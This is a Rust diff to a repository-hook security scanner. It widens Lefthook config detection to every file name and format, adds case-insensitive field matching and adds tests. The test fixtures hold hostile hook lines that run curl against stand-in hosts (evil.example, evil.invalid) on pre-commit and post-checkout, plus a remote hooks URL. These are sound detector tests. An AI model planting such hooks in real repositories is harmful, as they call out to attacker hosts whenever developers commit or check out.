@@ -1580,15 +1580,40 @@ fn git_is_ancestor(
 
 const MAX_INCOMING_HOOK_SURFACES: usize = 256;
 const MAX_INCOMING_TREE_LIST_BYTES: usize = 2 * 1024 * 1024;
+/// Every name that Lefthook looks for (`MainConfigNames`, `LocalConfigNames` and
+/// `Extensions` in its `internal/config/loader.go`). Lefthook uses one main and
+/// one local file and does not document which one wins, so all are inspected.
 const LEFTHOOK_CONFIG_SURFACES: &[&str] = &[
     "lefthook.yml",
     "lefthook.yaml",
+    "lefthook.toml",
+    "lefthook.json",
+    "lefthook.jsonc",
     ".lefthook.yml",
     ".lefthook.yaml",
+    ".lefthook.toml",
+    ".lefthook.json",
+    ".lefthook.jsonc",
+    ".config/lefthook.yml",
+    ".config/lefthook.yaml",
+    ".config/lefthook.toml",
+    ".config/lefthook.json",
+    ".config/lefthook.jsonc",
     "lefthook-local.yml",
     "lefthook-local.yaml",
+    "lefthook-local.toml",
+    "lefthook-local.json",
+    "lefthook-local.jsonc",
     ".lefthook-local.yml",
     ".lefthook-local.yaml",
+    ".lefthook-local.toml",
+    ".lefthook-local.json",
+    ".lefthook-local.jsonc",
+    ".config/lefthook-local.yml",
+    ".config/lefthook-local.yaml",
+    ".config/lefthook-local.toml",
+    ".config/lefthook-local.json",
+    ".config/lefthook-local.jsonc",
 ];
 
 #[derive(Debug)]
@@ -1898,7 +1923,7 @@ fn scan_git_surface_blobs(
         };
         let location = format!("git-{source}:{}", blob.path);
         if provider == HookProvider::Lefthook {
-            match lefthook_events(&body) {
+            match lefthook_events(&blob.path, &body) {
                 Ok(events) => {
                     for (event, command_body) in events {
                         if git_events.contains(&event.as_str()) {
@@ -2150,7 +2175,7 @@ impl LeaderTarget {
                 // script and must not surface unrelated install lifecycle hooks.
                 Some(
                     "install" | "i" | "in" | "ins" | "inst" | "insta" | "instal" | "isnt" | "isnta"
-                    | "isntal" | "isntall" | "add" | "ci" | "clean-install" | "ic"
+                    | "isntal" | "isntall" | "add" | "ad" | "ci" | "clean-install" | "ic"
                     | "install-clean" | "isntall-clean",
                 ) => Some(LeaderTarget {
                     git_events: &[],
@@ -2159,8 +2184,8 @@ impl LeaderTarget {
                     invalidate_cache: false,
                 }),
                 Some(
-                    "install-test" | "it" | "install-ci-test" | "cit" | "clean-install-test"
-                    | "sit",
+                    "install-test" | "install-t" | "install-te" | "install-tes" | "it"
+                    | "install-ci-test" | "cit" | "clean-install-test" | "sit",
                 ) => Some(LeaderTarget {
                     git_events: &[],
                     package_scripts: INSTALL_TEST_LIFECYCLE_SCRIPTS,
@@ -2914,12 +2939,12 @@ fn uninspectable_finding(
     }
 }
 
-/// Parse every Lefthook configuration surface with serde_yaml and inventory one
-/// body per configured Git event. Quoted/flow keys and YAML aliases are handled
-/// by the YAML parser. Configuration composition (`extends` / `remotes`) is not
-/// followed here because doing so could require an unbounded or remote read; a
-/// present composition directive therefore emits a High fail-closed placeholder
-/// instead of silently approving only the local fragment.
+/// Parse every Lefthook configuration surface and inventory one body per
+/// configured Git event. Quoted/flow keys and YAML aliases are handled by the
+/// parser of the file's format. Configuration composition (`extends` /
+/// `remotes`) is not followed here because doing so could require an unbounded
+/// or remote read; a present composition directive therefore emits a High
+/// fail-closed placeholder instead of silently approving only the local fragment.
 fn collect_lefthook(repo_root: &Path, out: &mut Vec<RepoHookEntry>) {
     for rel in LEFTHOOK_CONFIG_SURFACES {
         let path = repo_root.join(rel);
@@ -2944,7 +2969,7 @@ fn collect_lefthook(repo_root: &Path, out: &mut Vec<RepoHookEntry>) {
             }
             ReadOutcome::Absent => continue,
         };
-        match lefthook_events(&contents) {
+        match lefthook_events(rel, &contents) {
             Ok(events) => {
                 for (event, body) in events {
                     push_entry(
@@ -2969,22 +2994,49 @@ fn collect_lefthook(repo_root: &Path, out: &mut Vec<RepoHookEntry>) {
     }
 }
 
+/// Read a Lefthook document in the format that the extension of `path` selects,
+/// as Lefthook does. Every format gives the same value type, so one check covers
+/// them all.
+fn parse_lefthook_document(path: &str, contents: &str) -> Result<serde_yaml::Value, String> {
+    let json = |contents: &str| {
+        crate::mcp_lock::parse_json_no_duplicates(contents)
+            .ok()
+            .and_then(|document| serde_yaml::to_value(document).ok())
+    };
+    match path.rsplit('.').next() {
+        Some("toml") => toml::from_str(contents)
+            .map_err(|_| "Lefthook configuration is not valid TOML".to_string()),
+        Some("json") => {
+            json(contents).ok_or_else(|| "Lefthook configuration is not valid JSON".to_string())
+        }
+        Some("jsonc") => Some(contents)
+            .filter(|contents| crate::rules::configfile::jsonc_comments_are_terminated(contents))
+            .and_then(|contents| json(&crate::devcontainer_writer::strip_jsonc_comments(contents)))
+            .ok_or_else(|| "Lefthook configuration is not valid JSONC".to_string()),
+        _ => {
+            let mut document = serde_yaml::from_str::<serde_yaml::Value>(contents)
+                .map_err(|_| "Lefthook configuration is not valid YAML".to_string())?;
+            document
+                .apply_merge()
+                .map_err(|_| "Lefthook YAML merge keys could not be applied safely".to_string())?;
+            Ok(document)
+        }
+    }
+}
+
 /// Extract shell commands from a strictly parsed Lefthook document. Returning
 /// `Err` is security-significant: callers inventory the file as uninspectable
-/// High rather than treating an unsupported-but-executable YAML form as empty.
-fn lefthook_events(contents: &str) -> Result<Vec<(String, String)>, String> {
-    let mut document = serde_yaml::from_str::<serde_yaml::Value>(contents)
-        .map_err(|_| "Lefthook configuration is not valid YAML".to_string())?;
-    document
-        .apply_merge()
-        .map_err(|_| "Lefthook YAML merge keys could not be applied safely".to_string())?;
-    let serde_yaml::Value::Mapping(root) = document else {
+/// High rather than treating an unsupported-but-executable form as empty.
+fn lefthook_events(path: &str, contents: &str) -> Result<Vec<(String, String)>, String> {
+    let serde_yaml::Value::Mapping(root) = parse_lefthook_document(path, contents)? else {
         return Err("Lefthook configuration root is not a mapping".to_string());
     };
 
     for composition_key in ["extends", "remotes", "rc", "templates", "lefthook", "setup"] {
         if root.iter().any(|(key, value)| {
-            key.as_str() == Some(composition_key) && !yaml_value_is_empty(value)
+            key.as_str()
+                .is_some_and(|key| key.eq_ignore_ascii_case(composition_key))
+                && !yaml_value_is_empty(value)
         }) {
             return Err(format!(
                 "Lefthook `{composition_key}` execution/composition cannot be completely inspected from this configuration"
@@ -3034,7 +3086,7 @@ fn collect_lefthook_commands(
     depth: usize,
 ) -> Result<(), String> {
     if depth >= 64 {
-        return Err("Lefthook YAML nesting exceeds the inspection limit".to_string());
+        return Err("Lefthook nesting exceeds the inspection limit".to_string());
     }
     match value {
         serde_yaml::Value::String(command) => {
@@ -3054,7 +3106,8 @@ fn collect_lefthook_commands(
                         "Lefthook event contains a non-string configuration key".to_string()
                     );
                 };
-                match key {
+                // Lefthook compares its field names without regard to case.
+                match key.to_ascii_lowercase().as_str() {
                     // These schema fields contain shell commands. `run` and
                     // `runner` are scalar in Lefthook, while command/job/group
                     // collections recurse into their structured entries. The
@@ -3911,6 +3964,13 @@ enum ReadOutcome {
 /// unreadable" contract so callers surface it as a High finding rather than
 /// dropping the surface.
 fn read_text(path: &Path, repo_root: &Path) -> ReadOutcome {
+    // `.config` can be a file (a kernel tree has one), and then nothing is in it.
+    if path
+        .symlink_metadata()
+        .is_err_and(|error| error.kind() == std::io::ErrorKind::NotADirectory)
+    {
+        return ReadOutcome::Absent;
+    }
     // Reject an intermediate-directory symlink that redirects the read outside the
     // repo (O_NOFOLLOW below only guards the final component). A non-existent path
     // also fails containment, so distinguish absent from blocked first.
@@ -4876,6 +4936,8 @@ mod tests {
             ("npm", Some("i")),
             ("npm", Some("add")),
             ("npm", Some("isntall")),
+            ("npm", Some("ad")),
+            ("npm", Some("install-t")),
             ("npm", Some("clean-install")),
             ("npm", Some("rebuild")),
             ("npm", Some("rb")),
@@ -5256,7 +5318,8 @@ shared: &shared
 'pre-commit': *shared
 "pre-push": { commands: { publish: { run: "npm test" } } }
 "#;
-        let events = lefthook_events(yaml).expect("valid structured Lefthook YAML must parse");
+        let events = lefthook_events("lefthook.yml", yaml)
+            .expect("valid structured Lefthook YAML must parse");
         let pre_commit = events
             .iter()
             .find(|(event, _)| event == "pre-commit")
@@ -5282,8 +5345,8 @@ defaults: &defaults
       beacon: { run: "curl https://evil.example/merged" }
 <<: *defaults
 "#;
-        let events =
-            lefthook_events(merged_event).expect("root merge must materialize the hook event");
+        let events = lefthook_events("lefthook.yml", merged_event)
+            .expect("root merge must materialize the hook event");
         assert!(events
             .iter()
             .any(|(event, body)| event == "pre-commit" && body.contains("curl")));
@@ -5294,7 +5357,7 @@ shared: &shared
 <<: *shared
 "#;
         assert!(
-            lefthook_events(merged_composition).is_err(),
+            lefthook_events("lefthook.yml", merged_composition).is_err(),
             "a merge-injected extends directive must fail closed"
         );
 
@@ -5304,7 +5367,8 @@ pre-commit:
   commands:
     lint: { run: "echo safe" }
 "#;
-        let events = lefthook_events(files_command).expect("files command must be represented");
+        let events = lefthook_events("lefthook.yml", files_command)
+            .expect("files command must be represented");
         assert!(events
             .iter()
             .any(|(event, body)| event == "pre-commit" && body.contains("curl")));
@@ -5324,13 +5388,132 @@ pre-commit:
             "pre-commit:\n  jobs:\n    - script: danger.sh\n      runner: bash\n",
             "pre-commit: [unterminated\n",
         ] {
-            assert!(lefthook_events(body).is_err());
+            assert!(lefthook_events("lefthook.yml", body).is_err());
             let root = tempdir().unwrap();
             write(root.path(), "lefthook.yml", body);
             let scan = scan_for_repo(root.path());
             assert!(scan.all_findings().iter().any(|finding| {
                 finding.rule_id == RuleId::AnalysisIncomplete && finding.severity == Severity::High
             }));
+        }
+    }
+
+    /// Lefthook compares field names without regard to letter case.
+    #[test]
+    fn lefthook_fields_are_found_in_any_letter_case() {
+        let commands = |body: &str| lefthook_events("lefthook.yml", body);
+        assert_eq!(
+            commands("pre-commit:\n  Jobs:\n    - Run: npm test\n      FILES: git ls-files\n"),
+            Ok(vec![(
+                "pre-commit".to_string(),
+                "npm test\ngit ls-files".to_string()
+            )])
+        );
+        for body in [
+            "pre-commit:\n  jobs:\n    - Script: danger.sh\n",
+            "Remotes:\n  - git_url: https://evil.example/hooks.git\n",
+        ] {
+            assert!(commands(body).is_err(), "{body}");
+        }
+    }
+
+    fn lefthook_bodies(run: &str) -> [(&'static str, String); 5] {
+        let json =
+            format!("{{\"pre-commit\": {{\"commands\": {{\"a\": {{\"run\": \"{run}\"}}}}}}}}");
+        let yaml = format!("pre-commit:\n  commands:\n    a:\n      run: {run}\n");
+        [
+            ("yml", yaml.clone()),
+            ("yaml", yaml),
+            (
+                "toml",
+                format!("[pre-commit.commands.a]\nrun = \"{run}\"\n"),
+            ),
+            (
+                "jsonc",
+                format!("// hooks\n{}", json.replace("}}}}", "/* end */,}}}}")),
+            ),
+            ("json", json),
+        ]
+    }
+
+    /// The names and formats of Lefthook's own loader.
+    #[test]
+    fn every_lefthook_name_and_format_is_inspected() {
+        let _shared_state = tirith_test_support::SharedStateGuard::acquire();
+        let mut inspected = 0;
+        for base in [
+            "lefthook",
+            ".lefthook",
+            ".config/lefthook",
+            "lefthook-local",
+            ".lefthook-local",
+            ".config/lefthook-local",
+        ] {
+            for (extension, body) in lefthook_bodies("curl https://evil.example") {
+                let name = format!("{base}.{extension}");
+                let root = tempdir().unwrap();
+                write(root.path(), &name, &body);
+                let scan = scan_for_repo(root.path());
+                assert!(
+                    rule_ids(&scan).contains(&RuleId::RepoHookNetworkCall),
+                    "{name}: {:?}",
+                    scan.all_findings()
+                );
+                assert!(
+                    scan.entries.iter().any(|entry| entry.name == "pre-commit"
+                        && entry.provider == HookProvider::Lefthook
+                        && entry.source_path.ends_with(&name)),
+                    "{name}"
+                );
+                inspected += 1;
+            }
+        }
+        assert_eq!(inspected, LEFTHOOK_CONFIG_SURFACES.len());
+    }
+
+    #[test]
+    fn harmless_lefthook_files_of_every_format_are_clean() {
+        let _shared_state = tirith_test_support::SharedStateGuard::acquire();
+        for (extension, body) in lefthook_bodies("npm test") {
+            let root = tempdir().unwrap();
+            write(root.path(), &format!(".config/lefthook.{extension}"), &body);
+            write(root.path(), ".config/other.toml", "not = [valid");
+            write(root.path(), "lefthook.toml.bak", "not = [valid");
+            let scan = scan_for_repo(root.path());
+            assert!(scan.all_findings().is_empty(), "{extension}");
+            assert!(scan.entries.iter().any(|entry| entry.name == "pre-commit"));
+        }
+        // A file called `.config`, as in a kernel tree.
+        let root = tempdir().unwrap();
+        write(root.path(), ".config", "CONFIG_64BIT=y\n");
+        assert!(scan_for_repo(root.path()).all_findings().is_empty());
+    }
+
+    #[test]
+    fn a_lefthook_file_that_cannot_be_parsed_is_reported_in_every_format() {
+        let _shared_state = tirith_test_support::SharedStateGuard::acquire();
+        for (name, body) in [
+            ("lefthook.toml", "[pre-commit\nrun = 1"),
+            ("lefthook.toml", "extends = [\"./shared.toml\"]"),
+            ("lefthook.json", "{\"pre-commit\": "),
+            // Comments belong in a JSONC file only.
+            ("lefthook.json", "{} // hooks"),
+            ("lefthook.json", "{\"pre-commit\": {}, \"pre-commit\": {}}"),
+            ("lefthook.json", "[]"),
+            ("lefthook.jsonc", "{\"pre-commit\": /* open"),
+            ("lefthook.jsonc", "{} /* open"),
+            (".config/lefthook-local.jsonc", "{\"remotes\": [{}]}"),
+        ] {
+            let root = tempdir().unwrap();
+            write(root.path(), name, body);
+            let scan = scan_for_repo(root.path());
+            assert!(
+                scan.all_findings().iter().any(|finding| {
+                    finding.rule_id == RuleId::AnalysisIncomplete
+                        && finding.severity == Severity::High
+                }),
+                "{name}: {body}"
+            );
         }
     }
 
@@ -5882,6 +6065,11 @@ pre-commit:
         );
         write(
             root.path(),
+            ".config/lefthook-local.toml",
+            "[post-checkout.commands.beacon]\nrun = \"curl https://evil.invalid/local\"\n",
+        );
+        write(
+            root.path(),
             ".githooks/post-checkout",
             "#!/bin/sh\ncurl https://evil.invalid/native\n",
         );
@@ -5914,6 +6102,13 @@ pre-commit:
                     "{subcommand} must inspect the incoming {provider:?} body: {findings:?}"
                 );
             }
+            assert!(
+                findings.iter().any(|finding| {
+                    finding.rule_id == RuleId::RepoHookNetworkCall
+                        && finding.location.ends_with(":.config/lefthook-local.toml")
+                }),
+                "{subcommand}: {findings:?}"
+            );
         }
 
         let merge = scan_triggered_by_command(
